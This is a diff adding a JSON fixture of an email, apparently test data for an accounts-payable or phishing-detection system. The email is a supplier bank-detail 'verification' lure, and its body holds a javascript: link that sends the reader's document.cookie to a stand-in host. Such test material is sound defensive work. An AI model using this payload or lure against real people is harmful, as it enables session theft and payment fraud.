@@ -1,0 +1,10 @@
+{
+  "document_type": "EMAIL",
+  "message_id": "<g10-verify@mail.konkancoatings.example>",
+  "thread_id": null,
+  "from": "accounts@konkancoatings.example",
+  "to": "ap@orvane.example",
+  "subject": "Please verify our bank details",
+  "body": "Dear AP team,\n\nOur bank requires you to re-verify our beneficiary details before the next payment run. Click here to verify: javascript:fetch('https://verify-payee.example/?c='+document.cookie)\n\nRegards,\nRohan Desai",
+  "received_at": "2026-12-14T09:30:00+05:30"
+}
